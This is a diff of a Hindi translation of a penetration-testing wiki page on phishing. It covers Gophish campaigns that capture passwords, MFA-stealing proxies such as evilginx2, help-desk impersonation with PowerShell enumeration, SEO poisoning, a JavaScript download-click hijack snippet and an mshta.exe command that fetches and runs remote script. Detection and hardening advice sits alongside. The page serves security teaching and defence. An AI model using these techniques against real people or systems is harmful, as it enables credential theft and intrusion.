 - किसी **मौजूद न होने वाले पते** पर ईमेल भेजें और देखें कि जवाब में कोई हस्ताक्षर है या नहीं।
-- info@ex.com या press@ex.com या public@ex.com जैसे **सार्वजनिक ईमेल** खोजें, उन्हें ईमेल भेजें और जवाब का इंतज़ार करें।
-- खोजे गए **किसी मान्य ईमेल** से संपर्क करने की कोशिश करें और जवाब का इंतज़ार करें
+- info@ex.com या press@ex.com या public@ex.com जैसे **सार्वजनिक ईमेल पतों** को खोजें, उन पर ईमेल भेजें और जवाब की प्रतीक्षा करें।
+- किसी **खोजे गए वैध ईमेल पते** से संपर्क करने की कोशिश करें और जवाब की प्रतीक्षा करें
 
-![Sending Profile - Email Template: खोजे गए किसी मान्य ईमेल से संपर्क करने की कोशिश करें और जवाब का इंतज़ार करें](<../../images/image (80).png>)
+![भेजने की प्रोफ़ाइल - ईमेल टेम्पलेट: किसी खोजे गए वैध ईमेल पते से संपर्क करने की कोशिश करें और जवाब की प्रतीक्षा करें](<../../images/image (80).png>)
 
 > [!TIP]
-> Email Template में **भेजने के लिए फ़ाइलें अटैच करने** की सुविधा भी है। अगर आप विशेष रूप से तैयार की गई फ़ाइलों/दस्तावेज़ों से NTLM challenges भी चुराना चाहते हैं, तो [यह पेज पढ़ें](../../windows-hardening/ntlm/places-to-steal-ntlm-creds.md)।
+> ईमेल टेम्पलेट आपको **भेजने के लिए फ़ाइलें संलग्न करने** की सुविधा भी देता है। यदि आप विशेष रूप से तैयार की गई फ़ाइलों/दस्तावेज़ों का उपयोग करके NTLM चुनौतियाँ भी चुराना चाहते हैं, तो [यह पृष्ठ पढ़ें](../../windows-hardening/ntlm/places-to-steal-ntlm-creds.md)।
 
-### Landing Page
+### <span class="translation-source-anchor" id="landing-page"></span>लैंडिंग पेज
 
 - एक **नाम** लिखें
-- वेब पेज का **HTML code लिखें**। ध्यान दें कि आप वेब पेज **import** कर सकते हैं।
-- **Capture Submitted Data** और **Capture Passwords** को चुनें
-- एक **redirection** सेट करें
+- वेब पेज का **HTML कोड लिखें**। ध्यान दें कि आप वेब पेज **इंपोर्ट** कर सकते हैं।
+- **सबमिट किया गया डेटा कैप्चर करें** और **पासवर्ड कैप्चर करें** को चुनें
+- एक **रीडायरेक्शन** सेट करें
 
-![Email Template - Landing Page: Capture Submitted Data और Capture Passwords को चुनें](<../../images/image (826).png>)
-
-> [!TIP]
-> आम तौर पर आपको पेज का HTML code संशोधित करना होगा और स्थानीय रूप से कुछ परीक्षण करने होंगे (शायद Apache server का उपयोग करके), **जब तक कि नतीजा आपकी पसंद का न हो जाए।** फिर, उस HTML code को बॉक्स में लिखें।\
-> ध्यान दें कि अगर आपको HTML के लिए **कुछ static resources** इस्तेमाल करने हैं (शायद कुछ CSS और JS pages), तो आप उन्हें _**/opt/gophish/static/endpoint**_ में सहेज सकते हैं और फिर _**/static/\<filename>**_ से उन तक पहुँच सकते हैं।
+![ईमेल टेम्पलेट - लैंडिंग पेज: सबमिट किया गया डेटा कैप्चर करें और पासवर्ड कैप्चर करें को चुनें](<../../images/image (826).png>)
 
 > [!TIP]
-> Redirection के लिए, आप **उपयोगकर्ताओं को पीड़ित की वैध मुख्य वेब पेज पर भेज सकते हैं**, या उदाहरण के लिए उन्हें _/static/migration.html_ पर भेज सकते हैं, जहाँ कुछ **spinning wheel (**[**https://loading.io/**](https://loading.io)**) 5 seconds तक दिखाएँ और फिर बताएँ कि प्रक्रिया सफल रही**।
+> आमतौर पर आपको पेज के HTML कोड में बदलाव करने होंगे और स्थानीय स्तर पर कुछ परीक्षण करने होंगे (शायद किसी Apache सर्वर का उपयोग करके), **जब तक परिणाम आपको पसंद न आ जाएँ।** फिर उस HTML कोड को बॉक्स में लिखें।\
+> ध्यान दें कि यदि आपको HTML के लिए **कुछ स्थिर संसाधनों** (शायद कुछ CSS और JS पेज) का उपयोग करना हो, तो उन्हें _**/opt/gophish/static/endpoint**_ में सहेज सकते हैं और फिर उन्हें _**/static/\<filename>**_ से एक्सेस कर सकते हैं
 
-### Users & Groups
+> [!TIP]
+> रीडायरेक्शन के लिए, आप **उपयोगकर्ताओं को पीड़ित के वैध मुख्य वेब पेज पर रीडायरेक्ट कर सकते हैं** , या उदाहरण के लिए उन्हें _/static/migration.html_ पर रीडायरेक्ट कर सकते हैं, कुछ **स्पिनिंग व्हील (**[**https://loading.io/**](https://loading.io)**) 5 सेकंड तक दिखाएँ और फिर बताएँ कि प्रक्रिया सफल रही**।
 
-- एक नाम सेट करें
-- **डेटा import करें** (ध्यान दें कि उदाहरण के लिए template इस्तेमाल करने हेतु, आपको हर उपयोगकर्ता का first name, last name और email address चाहिए)
+### <span class="translation-source-anchor" id="users--groups"></span>उपयोगकर्ता और समूह
 
-![Landing Page - Users & Groups: डेटा import करें (ध्यान दें कि उदाहरण के लिए template इस्तेमाल करने हेतु, आपको हर उपयोगकर्ता का first name, last name और email address चाहिए)](<../../images/image (163).png>)
+- नाम सेट करें
+- **डेटा आयात करें** (ध्यान दें कि उदाहरण के लिए टेम्पलेट का उपयोग करने हेतु आपको प्रत्येक उपयोगकर्ता का पहला नाम, उपनाम और ईमेल पता चाहिए)
 
-### Campaign
+![लैंडिंग पेज - उपयोगकर्ता और समूह: डेटा आयात करें (ध्यान दें कि उदाहरण के लिए टेम्पलेट का उपयोग करने हेतु आपको प्रत्येक उपयोगकर्ता का पहला नाम, उपनाम और ईमेल पता चाहिए)](<../../images/image (163).png>)
 
-अंत में, नाम, email template, landing page, URL, sending profile और group चुनकर एक campaign बनाएँ। ध्यान दें कि URL वह link होगा जो पीड़ितों को भेजा जाएगा।
+### <span class="translation-source-anchor" id="campaign"></span>अभियान
 
-ध्यान दें कि **Sending Profile से आप यह देखने के लिए test email भेज सकते हैं कि अंतिम phishing email कैसा दिखाई देगा**:
+अंत में, नाम, ईमेल टेम्पलेट, लैंडिंग पेज, URL, भेजने की प्रोफ़ाइल और समूह चुनकर एक अभियान बनाएँ। ध्यान दें कि URL वह लिंक होगा जो पीड़ितों को भेजा जाएगा।
 
-![Users & Groups - Campaign: ध्यान दें कि Sending Profile से आप यह देखने के लिए test email भेज सकते हैं कि अंतिम phishing email कैसा दिखाई देगा](<../../images/image (192).png>)
+ध्यान दें कि **भेजने की प्रोफ़ाइल से एक परीक्षण ईमेल भेजा जा सकता है, ताकि देखा जा सके कि अंतिम फ़िशिंग ईमेल कैसा दिखेगा**:
 
-सब कुछ तैयार होने पर, बस campaign लॉन्च करें!
+![उपयोगकर्ता और समूह - अभियान: ध्यान दें कि भेजने की प्रोफ़ाइल से एक परीक्षण ईमेल भेजा जा सकता है, ताकि देखा जा सके कि अंतिम फ़िशिंग ईमेल कैसा दिखेगा](<../../images/image (192).png>)
 
-## Website Cloning
+सब कुछ तैयार हो जाने पर, बस अभियान शुरू करें!
 
-अगर किसी भी वजह से आप वेबसाइट clone करना चाहते हैं, तो यह पेज देखें:
+## <span class="translation-source-anchor" id="website-cloning"></span>वेबसाइट क्लोन करना
+
+यदि किसी कारण से आप वेबसाइट क्लोन करना चाहते हैं, तो यह पेज देखें:
 
 
 {{#ref}}
 clone-a-website.md
 {{#endref}}
 
-## Backdoored Documents & Files
+## <span class="translation-source-anchor" id="backdoored-documents--files"></span>बैकडोर वाले दस्तावेज़ और फ़ाइलें
 
-कुछ phishing assessments (मुख्य रूप से Red Teams के लिए) में आप **किसी तरह के backdoor वाली फ़ाइलें भी भेजना चाहेंगे** (शायद C2 या शायद ऐसा कुछ जो authentication शुरू कर दे)।\
+कुछ फ़िशिंग आकलनों में (मुख्यतः रेड टीमों के लिए) आप **किसी तरह का बैकडोर रखने वाली फ़ाइलें भी भेजना चाहेंगे** (हो सकता है कोई C2, या शायद ऐसी कोई चीज़ जो प्रमाणीकरण शुरू कर दे)।\
 कुछ उदाहरणों के लिए यह पेज देखें:
 
 
@@ -427,57 +427,57 @@ clone-a-website.md
 phishing-documents.md
 {{#endref}}
 
-## Phishing MFA
+## <span class="translation-source-anchor" id="phishing-mfa"></span>फ़िशिंग MFA
 
-### Via Proxy MitM
+### <span class="translation-source-anchor" id="via-proxy-mitm"></span>प्रॉक्सी MitM के ज़रिए
 
-पिछला attack काफ़ी चालाक है, क्योंकि इसमें आप असली वेबसाइट का रूप धरते हैं और उपयोगकर्ता द्वारा दर्ज की गई जानकारी इकट्ठा करते हैं। दुर्भाग्य से, अगर उपयोगकर्ता ने सही password दर्ज नहीं किया या आपके द्वारा नक़ल किए गए application में 2FA कॉन्फ़िगर है, तो **यह जानकारी आपको धोखे में आए उपयोगकर्ता का रूप धरने नहीं देगी**।
+पिछला हमला काफ़ी चतुर है, क्योंकि आप एक असली वेबसाइट का रूप धरते हैं और उपयोगकर्ता द्वारा दर्ज की गई जानकारी इकट्ठा करते हैं। दुर्भाग्य से, यदि उपयोगकर्ता ने सही पासवर्ड नहीं डाला या आपके नकली एप्लिकेशन में 2FA कॉन्फ़िगर है, तो **यह जानकारी आपको बहकाए गए उपयोगकर्ता का रूप धरने में मदद नहीं करेगी**।
 
-यहीं [**evilginx2**](https://github.com/kgretzky/evilginx2)**,** [**CredSniper**](https://github.com/ustayready/CredSniper) और [**muraena**](https://github.com/muraenateam/muraena) जैसे tools काम आते हैं। यह tool आपको MitM जैसा attack करने देता है। मूल रूप से, attack इस तरह काम करता है:
+यहीं [**evilginx2**](https://github.com/kgretzky/evilginx2)**,** [**CredSniper**](https://github.com/ustayready/CredSniper) और [**muraena**](https://github.com/muraenateam/muraena) जैसे टूल उपयोगी होते हैं। यह टूल आपको MitM जैसे हमले करने की सुविधा देता है। मूल रूप से, हमले का तरीका इस प्रकार है:
 
-1. आप असली वेबपेज के login form का **रूप धरते हैं**।
-2. उपयोगकर्ता आपके नकली पेज पर अपने **credentials भेजता है** और tool उन्हें असली वेबपेज पर भेजता है, **और जाँचता है कि credentials काम करते हैं या नहीं**।
-3. अगर account में **2FA** कॉन्फ़िगर है, तो MitM पेज उसके लिए पूछेगा और **उपयोगकर्ता के उसे दर्ज करते ही**, tool उसे असली वेबपेज पर भेज देगा।
-4. उपयोगकर्ता के authenticated हो जाने पर, MitM करते समय उसके हर interaction से **credentials, 2FA, cookie और कोई भी जानकारी आपके (attacker के) पास capture हो जाएगी**।
+1. आप असली वेबपेज के लॉगिन फ़ॉर्म का **रूप धरते हैं**।
+2. उपयोगकर्ता अपने **प्रमाण-पत्र** आपके नकली पेज पर **भेजता है** और टूल उन्हें असली वेबपेज पर भेजता है, **और जाँचता है कि प्रमाण-पत्र काम करते हैं या नहीं**।
+3. यदि खाते में **2FA** कॉन्फ़िगर है, तो MitM पेज उसका अनुरोध करेगा और **उपयोगकर्ता के उसे दर्ज करते ही** , टूल उसे असली वेबपेज पर भेज देगा।
+4. उपयोगकर्ता के प्रमाणित हो जाने पर, एक हमलावर के रूप में आप MitM के दौरान टूल के हर इंटरैक्शन में **प्रमाण-पत्र, 2FA, कुकी और अन्य सारी जानकारी हासिल कर चुके होंगे**।
 
-### Via VNC
+### <span class="translation-source-anchor" id="via-vnc"></span>VNC के ज़रिए
 
-क्या होगा अगर **पीड़ित को असली पेज जैसी दिखने वाली किसी malicious page पर भेजने** के बजाय, आप उसे **असली वेबपेज से जुड़े browser वाले VNC session पर भेजें**? आप देख पाएँगे कि वह क्या करता है, password, इस्तेमाल किया गया MFA, cookies वगैरह चुरा पाएँगे...\
+क्या हो अगर मूल पेज जैसा दिखने वाला **दुर्भावनापूर्ण पेज पीड़ित को भेजने** के बजाय, आप उसे असली वेब पेज से जुड़े ब्राउज़र वाले **VNC सत्र में भेजें**? आप देख पाएँगे कि वह क्या करता है, पासवर्ड, इस्तेमाल किया गया MFA, कुकीज़ चुरा पाएँगे...\
 आप यह [**EvilnVNC**](https://github.com/JoelGMSec/EvilnoVNC) से कर सकते हैं।<sup>[[3]](#references)[[4]](#references)</sup>
 
-## Detecting the detection
+## <span class="translation-source-anchor" id="detecting-the-detection"></span>पता लगने का पता लगाना
 
-ज़ाहिर है, यह पता लगाने के सबसे अच्छे तरीकों में से एक कि आप पकड़े गए हैं या नहीं, **अपने domain को blacklists में खोजना** है। अगर वह सूची में दिखता है, तो किसी तरह आपके domain को संदिग्ध माना गया है।\
-यह जाँचने का एक आसान तरीका कि आपका domain किसी blacklist में है या नहीं, [https://malwareworld.com/](https://malwareworld.com) का इस्तेमाल करना है।
+ज़ाहिर है, यह जानने का एक सबसे अच्छा तरीका कि आप पकड़े गए हैं या नहीं, **ब्लैकलिस्ट में अपना डोमेन खोजना** है। अगर यह सूचीबद्ध है, तो किसी तरह आपके डोमेन को संदिग्ध के रूप में पहचान लिया गया है।\
+यह जाँचने का एक आसान तरीका कि आपका डोमेन किसी ब्लैकलिस्ट में है या नहीं, इसका उपयोग करना है: [https://malwareworld.com/](https://malwareworld.com)
 
-हालाँकि, यह जानने के दूसरे तरीके भी हैं कि पीड़ित **खुले इंटरनेट पर संदिग्ध phishing गतिविधि को सक्रिय रूप से खोज रहा है या नहीं**, जैसा कि यहाँ बताया गया है:
+हालाँकि, यह जानने के दूसरे तरीके भी हैं कि पीड़ित **वास्तविक दुनिया में संदिग्ध फ़िशिंग गतिविधि की सक्रिय रूप से तलाश कर रहा है** , जैसा कि यहाँ समझाया गया है:
 
 
 {{#ref}}
 detecting-phising.md
 {{#endref}}
 
-आप पीड़ित के domain से **बहुत मिलते-जुलते नाम वाला domain खरीद सकते हैं** और/या अपने नियंत्रण वाले domain के किसी **subdomain** के लिए ऐसा **certificate बना सकते हैं जिसमें** पीड़ित के domain का **keyword** हो। अगर **पीड़ित** उनके साथ किसी तरह का **DNS या HTTP interaction** करता है, तो आपको पता चल जाएगा कि **वह संदिग्ध domains को सक्रिय रूप से खोज रहा है** और आपको बहुत stealth रहना होगा।<sup>[[2]](#references)</sup>
+आप पीड़ित के डोमेन **से मिलता-जुलता नाम वाला डोमेन खरीद** सकते हैं **और/या प्रमाणपत्र बना** सकते हैं, आपके नियंत्रण वाले डोमेन के किसी **सबडोमेन** के लिए, जिसमें पीड़ित के डोमेन का **कीवर्ड** **शामिल हो**। अगर **पीड़ित** उनसे किसी भी तरह की **DNS या HTTP गतिविधि** करता है, तो आपको पता चल जाएगा कि **वह संदिग्ध डोमेन सक्रिय रूप से खोज रहा है** और आपको बहुत सावधानी से काम लेना होगा।<sup>[[2]](#references)</sup>
 
-### Evaluate the phishing
+### <span class="translation-source-anchor" id="evaluate-the-phishing"></span>फ़िशिंग का मूल्यांकन करें
 
-यह जाँचने के लिए [**Phishious** ](https://github.com/Rices/Phishious)का उपयोग करें कि आपका email spam folder में जाएगा, block होगा या सफल रहेगा।
+यह जाँचने के लिए [**Phishious** ](https://github.com/Rices/Phishious)का उपयोग करें कि आपका ईमेल स्पैम फ़ोल्डर में जाएगा या ब्लॉक होगा अथवा सफल होगा।
 
-## High-Touch Identity Compromise (Help-Desk MFA Reset)
+## <span class="translation-source-anchor" id="high-touch-identity-compromise-help-desk-mfa-reset"></span>उच्च-स्पर्श पहचान से समझौता (हेल्प-डेस्क MFA रीसेट)
 
-आधुनिक intrusion sets, MFA को हराने के लिए, email lures को पूरी तरह छोड़कर **सीधे service-desk / identity-recovery workflow को निशाना बना रहे हैं**। यह attack पूरी तरह "living-off-the-land" है: valid credentials हासिल करने के बाद operator, built-in admin tooling का इस्तेमाल करके आगे बढ़ता है – किसी malware की ज़रूरत नहीं होती।<sup>[[6]](#references)</sup>
+आधुनिक घुसपैठ समूह तेजी से ईमेल के ज़रिए लुभाने की तरकीबों को पूरी तरह छोड़कर, MFA को निष्प्रभावी करने के लिए **सीधे सर्विस डेस्क / पहचान-पुनर्प्राप्ति कार्यप्रवाह को निशाना बना रहे हैं**।  यह हमला पूरी तरह से "लिविंग-ऑफ़-द-लैंड" है: एक बार ऑपरेटर के पास वैध क्रेडेंशियल आ जाएँ, तो वह अंतर्निहित एडमिन टूल्स का इस्तेमाल करके आगे बढ़ता है—किसी मैलवेयर की ज़रूरत नहीं होती।<sup>[[6]](#references)</sup>
 
-### Attack flow
-1. पीड़ित के बारे में जानकारी जुटाएँ
-   * LinkedIn, data breaches, सार्वजनिक GitHub आदि से व्यक्तिगत और कॉर्पोरेट जानकारी जुटाएँ।
-   * उच्च-मूल्य वाले identities (executives, IT, finance) की पहचान करें और password / MFA reset के लिए **सटीक help-desk प्रक्रिया** का पता लगाएँ।
-2. रियल-टाइम social engineering
-   * लक्ष्य का रूप धरकर help-desk को phone करें, Teams पर संपर्क करें या chat करें (अक्सर **spoofed caller-ID** या **cloned voice** के साथ)।
-   * ज्ञान-आधारित verification पास करने के लिए पहले से जुटाई गई PII दें।
-   * Agent को **MFA secret reset करने** या पंजीकृत mobile number पर **SIM-swap** करने के लिए मनाएँ।
-3. पहुँच मिलने के तुरंत बाद की कार्रवाइयाँ (वास्तविक मामलों में ≤60 min)
-   * किसी भी web SSO portal के ज़रिए foothold स्थापित करें।
-   * AD / AzureAD की जानकारी built-ins से जुटाएँ (कोई binaries drop किए बिना):
+### <span class="translation-source-anchor" id="attack-flow"></span>हमले का क्रम
+1. पीड़ित की जानकारी जुटाएँ 
+   * LinkedIn, डेटा लीक, सार्वजनिक GitHub आदि से निजी और कॉर्पोरेट जानकारी जुटाएँ।  
+   * उच्च-मूल्य वाली पहचानें (कार्यकारी अधिकारी, IT, वित्त) पहचानें और पासवर्ड / MFA रीसेट करने की **सटीक हेल्प-डेस्क प्रक्रिया** का पता लगाएँ।
+2. वास्तविक समय में सोशल इंजीनियरिंग  
+   * लक्ष्य का रूप धरकर हेल्प-डेस्क को फ़ोन करें, Teams या चैट करें (अक्सर **नकली कॉलर-ID** या **क्लोन की गई आवाज़** के साथ)।  
+   * ज्ञान-आधारित सत्यापन पास करने के लिए पहले से जुटाई गई PII दें।  
+   * एजेंट को **MFA सीक्रेट रीसेट करने** या पंजीकृत मोबाइल नंबर पर **SIM-स्वैप** करने के लिए मनाएँ।
+3. पहुँच के तुरंत बाद की कार्रवाइयाँ (वास्तविक मामलों में ≤60 मिनट)  
+   * किसी भी वेब SSO पोर्टल के ज़रिए पैर जमाएँ।  
+   * अंतर्निहित टूल्स का इस्तेमाल करके AD / AzureAD की जानकारी जुटाएँ (कोई बाइनरी फ़ाइल नहीं डाली जाती):
      ```powershell
      # list directory groups & privileged roles
      Get-ADGroup -Filter * -Properties Members | ?{$_.Members -match $env:USERNAME}
@@ -488,43 +488,43 @@ detecting-phising.md
      # Enumerate devices the account can login to
      Get-MgUserRegisteredDevice -UserId <user@corp.local>
      ```
-   * Environment में पहले से allowlist किए गए **WMI**, **PsExec**, या वैध **RMM** agents के ज़रिए lateral movement।
+   * **WMI**, **PsExec** या ऐसे वैध **RMM** एजेंटों के माध्यम से पार्श्व गति, जिन्हें पहले से ही परिवेश में अनुमति-सूची में शामिल किया गया है।
 
-### Detection & Mitigation
-* Help-desk identity recovery को **privileged operation** मानें – इसके लिए step-up auth और manager की approval अनिवार्य करें।
-* ऐसे alerts के लिए **Identity Threat Detection & Response (ITDR)** / **UEBA** rules deploy करें:  
-  * MFA method बदलने के बाद नए device / geo से authentication।  
-  * उसी principal का तुरंत elevation (user-→-admin)।  
-* Help-desk calls रिकॉर्ड करें और किसी भी reset से पहले **पहले से registered number पर call-back** अनिवार्य करें।
-* **Just-In-Time (JIT) / Privileged Access** लागू करें, ताकि नए reset किए गए accounts को high-privilege tokens अपने-आप न मिलें।
+### <span class="translation-source-anchor" id="detection--mitigation"></span>पहचान और शमन
+* हेल्प-डेस्क पहचान पुनर्प्राप्ति को **विशेषाधिकार-प्राप्त कार्रवाई** मानें – इसके लिए अतिरिक्त प्रमाणीकरण और प्रबंधक की स्वीकृति अनिवार्य करें।
+* **पहचान ख़तरा पहचान एवं प्रतिक्रिया (ITDR)** / **UEBA** नियम लागू करें, जो इन स्थितियों पर अलर्ट दें:  
+  * MFA विधि में बदलाव + नए डिवाइस / भौगोलिक स्थान से प्रमाणीकरण।  
+  * उसी प्रिंसिपल का तुरंत उच्चतर विशेषाधिकार प्राप्त करना (उपयोगकर्ता-→-व्यवस्थापक)।  
+* हेल्प-डेस्क कॉल रिकॉर्ड करें और किसी भी रीसेट से पहले **पहले से पंजीकृत नंबर पर वापस कॉल** करना अनिवार्य करें।
+* **जस्ट-इन-टाइम (JIT) / विशेषाधिकार-प्राप्त पहुँच** लागू करें, ताकि नए रीसेट किए गए खातों को **स्वचालित रूप से** उच्च-विशेषाधिकार वाले टोकन न मिलें।
 
 ---
 
-## बड़े पैमाने पर Deception – SEO Poisoning और “ClickFix” Campaigns
-Commodity crews, high-touch ops की लागत की भरपाई mass attacks से करते हैं, जिनमें **search engines और ad networks को delivery channel** बना दिया जाता है।<sup>[[6]](#references)</sup>
+## <span class="translation-source-anchor" id="at-scale-deception--seo-poisoning--clickfix-campaigns"></span>बड़े पैमाने पर धोखे की रणनीति – SEO पॉइज़निंग और “ClickFix” अभियान
+आम साइबर अपराधी दल बड़े पैमाने के हमलों से अधिक संसाधन-गहन अभियानों की लागत की भरपाई करते हैं, जिनमें **सर्च इंजन और विज्ञापन नेटवर्क को डिलीवरी चैनल बना दिया जाता है**।<sup>[[6]](#references)</sup>
 
-1. **SEO poisoning / malvertising** `chromium-update[.]site` जैसे नकली result को search ads में सबसे ऊपर दिखाता है।
-2. Victim एक छोटा **first-stage loader** (अक्सर JS/HTA/ISO) download करता है। Unit 42 ने ये उदाहरण देखे:
+1. **SEO पॉइज़निंग / मैलवर्टाइज़िंग** के ज़रिए `chromium-update[.]site` जैसे नकली नतीजे को सर्च विज्ञापनों में सबसे ऊपर पहुँचाया जाता है।
+2. पीड़ित एक छोटा **प्रथम-चरण लोडर** डाउनलोड करता है (अक्सर JS/HTA/ISO)। Unit 42 ने ये उदाहरण देखे हैं:
    * `RedLine stealer`
    * `Lumma stealer`
    * `Lampion Trojan`
-3. Loader browser cookies और credential DBs को exfiltrate करता है, फिर एक **silent loader** लाता है, जो *real-time* में तय करता है कि क्या deploy करना है:
-   * RAT (जैसे AsyncRAT, RustDesk)
-   * ransomware / wiper
-   * persistence component (registry Run key + scheduled task)
+3. लोडर ब्राउज़र कुकीज़ और क्रेडेंशियल डेटाबेस बाहर भेजता है, फिर एक **गुप्त लोडर** डाउनलोड करता है, जो *रीयल टाइम में* तय करता है कि क्या तैनात करना है:
+   * RAT (उदा. AsyncRAT, RustDesk)
+   * रैनसमवेयर / वाइपर
+   * स्थायित्व घटक (रजिस्ट्री Run कुंजी + शेड्यूल किया गया कार्य)
 
-### Hardening tips
-* नए registered domains को block करें और e-mail के साथ-साथ *search-ads* पर भी **Advanced DNS / URL Filtering** लागू करें।
-* Software installation को signed MSI / Store packages तक सीमित करें; policy के ज़रिए `HTA`, `ISO`, `VBS` execution को deny करें।
-* Browsers के child processes द्वारा installers खोलने पर नज़र रखें:
+### <span class="translation-source-anchor" id="hardening-tips"></span>सुरक्षा मज़बूत करने के सुझाव
+* नए पंजीकृत डोमेन ब्लॉक करें और ईमेल के साथ-साथ *सर्च-विज्ञापनों* पर भी **उन्नत DNS / URL फ़िल्टरिंग** लागू करें।
+* सॉफ़्टवेयर इंस्टॉल करने की अनुमति केवल हस्ताक्षरित MSI / Store पैकेजों को दें; नीति के अनुसार `HTA`, `ISO`, `VBS` को चलने से रोकें।
+* ब्राउज़र द्वारा इंस्टॉलर खोलने वाली चाइल्ड प्रक्रियाओं पर निगरानी रखें:
   ```yaml
   - parent_image: /Program Files/Google/Chrome/*
     and child_image: *\\*.exe
   ```
-* First-stage loaders द्वारा अक्सर दुरुपयोग किए जाने वाले LOLBins खोजें (जैसे `regsvr32`, `curl`, `mshta`)।
+* पहले चरण के लोडरों द्वारा अक्सर दुरुपयोग किए जाने वाले LOLBins की तलाश करें (उदा. `regsvr32`, `curl`, `mshta`)।
 
-### TDS handoff के साथ download-button click hijacking
-कुछ नकली software portals दिखने वाले download `href` को **वास्तविक** GitHub/release URL पर रखते हैं, लेकिन JavaScript में उपयोगकर्ता की **पहली** interaction को hijack करके पीड़ित को इसके बजाय **Traffic Distribution System (TDS)** chain में भेज देते हैं।<sup>[[9]](#references)</sup>
+### <span class="translation-source-anchor" id="download-button-click-hijacking-with-tds-handoff"></span>TDS हैंडऑफ़ के साथ डाउनलोड-बटन क्लिक का अपहरण
+कुछ नकली सॉफ़्टवेयर पोर्टल दिखाई देने वाले डाउनलोड `href` को **वास्तविक** GitHub/रिलीज़ URL पर ही रखते हैं, लेकिन JavaScript में उपयोगकर्ता की **पहली** गतिविधि का अपहरण करके पीड़ित को इसके बजाय **ट्रैफ़िक वितरण प्रणाली (TDS)** की श्रृंखला में भेज देते हैं।<sup>[[9]](#references)</sup>
 
 ```javascript
 const cachedOpen = window.open;
@@ -537,86 +537,86 @@ document.addEventListener(isChromeDesktop() ? "mousedown" : "click", (e) => {
 ```
 
 मुख्य विशेषताएँ:
-- Hook आमतौर पर `document` पर **capture phase** (`true`) में चलता है, इसलिए यह साइट के handlers से पहले fire होता है।
-- Chrome अक्सर `click` के बजाय `mousedown` का उपयोग करता है, ताकि redirect एक वैध **user gesture** से जुड़ा रहे और popup-blocker bypass बेहतर हो।
-- कुछ variants पहले `about:blank` खोलते हैं या `<a target="_blank">` clicks synthesize करते हैं, और TDS URL बाद में assign करते हैं।
-- Browser-side caps आमतौर पर `localStorage` में रहते हैं, इसलिए **पहला click** malware तक पहुँच सकता है, जबकि refreshes/retries पर benign दिखने वाला visible link खुलता है।
-- TDS referrer, entry domain, GEO, browser/device fingerprint, VPN/datacenter checks, click context और per-session counters के आधार पर पहुँच सीमित कर सकता है। इससे analyst replays के परिणाम हर बार अलग हो सकते हैं।
+- हुक आमतौर पर `document` पर **कैप्चर चरण** (`true`) में चलता है, इसलिए यह साइट के हैंडलरों से पहले सक्रिय हो जाता है।
+- Chrome अक्सर रीडायरेक्ट को एक वैध **उपयोगकर्ता जेस्चर** से जोड़कर रखने और पॉप-अप अवरोधक को बायपास करने की संभावना बढ़ाने के लिए `click` के बजाय `mousedown` का उपयोग करता है।
+- कुछ प्रकार पहले से `about:blank` खोलते हैं या `<a target="_blank">` क्लिक उत्पन्न करते हैं और बाद में ही TDS URL असाइन करते हैं।
+- ब्राउज़र-साइड सीमाएँ आम तौर पर `localStorage` में रहती हैं, इसलिए **पहला क्लिक** मैलवेयर तक पहुँच सकता है, जबकि रिफ्रेश/पुनः प्रयास किसी हानिरहित दिखने वाले दृश्यमान लिंक पर लौट जाते हैं।
+- TDS रेफ़रर, एंट्री डोमेन, GEO, ब्राउज़र/डिवाइस फ़िंगरप्रिंट, VPN/डेटासेंटर जाँच, क्लिक संदर्भ और प्रति-सत्र काउंटर के आधार पर पहुँच नियंत्रित कर सकता है, जिससे विश्लेषक द्वारा दोहराए गए परीक्षणों के नतीजे अनिश्चित हो जाते हैं।
 
-Defender के लिए सुझाव:
-- **दिखाए गए** `href` की तुलना click के समय बनाए गए **वास्तविक** navigation target से करें।
-- ऐसे `document.addEventListener(..., true)` handlers खोजें, जो `window.open`, `about:blank` या synthetic anchor clicks के साथ `preventDefault()` और `stopImmediatePropagation()` दोनों call करते हैं।
-- नए registered software-download domains के ऐसे समूहों को, जो सभी एक ही CloudFront/JS stage load करते हैं, SEO-poisoning/TDS pattern का high-signal संकेत मानें।
+डिफ़ेंडर के लिए सुझाव:
+- **दिखाए गए** `href` की तुलना क्लिक के समय तैयार हुए **वास्तविक** नेविगेशन लक्ष्य से करें।
+- ऐसे `document.addEventListener(..., true)` हैंडलरों की तलाश करें जो `window.open`, `about:blank` या कृत्रिम एंकर क्लिक के आसपास `preventDefault()` और `stopImmediatePropagation()` दोनों को कॉल करते हैं।
+- हाल ही में पंजीकृत उन सॉफ़्टवेयर-डाउनलोड डोमेनों के समूहों को SEO-विषाक्तीकरण/TDS पैटर्न का मज़बूत संकेत मानें, जो सभी एक ही CloudFront/JS चरण लोड करते हैं।
 
-### Fake verification pages से ClickFix + archive-जैसे दिखने वाले LOLBAS fetches
-कुछ TDS branches एक fake verification page पर पहुँचते हैं (Cloudflare/IUAM जैसी), जो victim को कोई trusted Windows binary चलाने के लिए कहता है:<sup>[[9]](#references)</sup>
+### <span class="translation-source-anchor" id="clickfix-from-fake-verification-pages--archive-looking-lolbas-fetches"></span>नकली सत्यापन पृष्ठों से ClickFix + संग्रह फ़ाइल जैसे दिखने वाले LOLBAS फ़ेच
+कुछ TDS शाखाएँ नकली सत्यापन पृष्ठ (Cloudflare/IUAM शैली) पर पहुँचती हैं, जो पीड़ित को किसी विश्वसनीय Windows बाइनरी को चलाने के लिए कहता है, जैसे:<sup>[[9]](#references)</sup>
 
 ```cmd
 C:\Windows\SysWOW64\mshta.exe https://example[.]com/navy.7z
 ```
 
-नोट्स:
-- `mshta.exe` response की शुरुआत में मौजूद **HTA/VBScript** को execute करता है, भले ही URL `.7z` archive होने का दिखावा करे; जोड़ी गई archive data पूरी तरह decoy हो सकती है।
-- आगे के stages अक्सर file type के बारे में झूठ बोलते रहते हैं (`.rtf` for PowerShell, `.asar` for Python, padded binaries वाली ZIPs), और फिर **manual PE mapping / in-memory execution** पर switch कर जाते हैं।
-- अगर आप ऐसी किसी chain पर प्रतिक्रिया दे रहे हैं, तो **पहली सफल run से network + memory** सुरक्षित रखें: बाद के replays में सिर्फ benign installer/SFX path दिख सकता है या payload/key release मूल TDS session से bound होने के कारण वे fail हो सकते हैं।
+Notes:
+- `mshta.exe` प्रतिक्रिया की शुरुआत में मौजूद **HTA/VBScript चलाता है**, भले ही URL किसी `.7z` संग्रह फ़ाइल का रूप क्यों न धरे; जोड़ा गया संग्रह डेटा पूरी तरह भटकाने के लिए हो सकता है।
